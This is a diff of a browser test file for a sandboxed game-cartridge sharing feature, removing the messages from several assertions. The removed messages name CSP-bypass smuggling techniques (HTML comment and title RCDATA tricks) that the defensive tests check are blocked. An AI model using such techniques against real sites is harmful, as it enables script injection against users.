     const tinyGameHtml = `<!DOCTYPE html><html><head><title>Pocket Spark</title></head><body><canvas id="g" width="240" height="120"></canvas><script>window.parent.postMessage({type:'SHARED_CART_BOOTED',payload:{title:document.title,origin:String(window.origin)}},'*');</script></body></html>`;
     const encoded = await encodeCartridgeHash(tinyGameHtml, { title: 'Pocket Spark', author: 'ShareTester' });
-    assert.ok(encoded.length < 1800, `Tier 1 hash must be < 1,800 chars (got ${encoded.length})`);
+    assert.ok(encoded.length < 1800);
 
     await page.goto(`${baseUrl}/${encoded.hash}`, { waitUntil: 'domcontentloaded' });
     await page.waitForSelector('#nexora-cartridge-frame', { timeout: 6000 });
@@ -508,9 +807,9 @@ try {
       heading: document.querySelector('.player-game-title')?.textContent?.trim(),
       booted: window.__sharedCartReady
     }));
-    assert.strictEqual(sharedState.pathname, '/cartridge/shared', '#cart= URL must route cleanly to /cartridge/shared');
-    assert.strictEqual(sharedState.heading, 'Pocket Spark', 'Decoded shared cartridge title must render');
-    assert.strictEqual(sharedState.booted.origin, 'null', 'Decoded shared cartridge must run in null-origin sandbox');
+    assert.strictEqual(sharedState.pathname, '/cartridge/shared');
+    assert.strictEqual(sharedState.heading, 'Pocket Spark');
+    assert.strictEqual(sharedState.booted.origin, 'null');
 
     await context.close();
   });
@@ -563,10 +862,10 @@ try {
     await page.waitForFunction(() => window.__redReports.length >= 1, null, { timeout: 6000 });
     const titleReport = await page.evaluate(() => window.__redReports[0]);
 
-    assert.strictEqual(commentReport.blocked, true, '<!-- <head> --> comment smuggling must NOT bypass CSP');
-    assert.strictEqual(commentReport.hasRtc, false, 'RTCPeerConnection must be disabled inside cartridge sandbox');
-    assert.strictEqual(titleReport.blocked, true, '<title><head></title> RCDATA smuggling must NOT bypass CSP');
-    assert.strictEqual(externalRequests.length, 0, 'Zero external requests may escape under CSP smuggling');
+    assert.strictEqual(commentReport.blocked, true);
+    assert.strictEqual(commentReport.hasRtc, false);
+    assert.strictEqual(titleReport.blocked, true);
+    assert.strictEqual(externalRequests.length, 0);
 
     await page.goto(`${baseUrl}/cartridge/rt-touch`, { waitUntil: 'domcontentloaded' });
     await page.waitForSelector('#cartridge-touch-btn');
@@ -575,7 +874,7 @@ try {
     await page.locator('#cartridge-touch-overlay [data-code="ArrowRight"]').dispatchEvent('pointerdown');
     await page.waitForTimeout(200);
     const keyPresses = await page.evaluate(() => window.__keyPresses);
-    assert.strictEqual(keyPresses.length, 1, `Virtual Touch Pad must fire 1 keydown event per press (got ${keyPresses.length})`);
+    assert.strictEqual(keyPresses.length, 1);
 
     await context.close();
   });
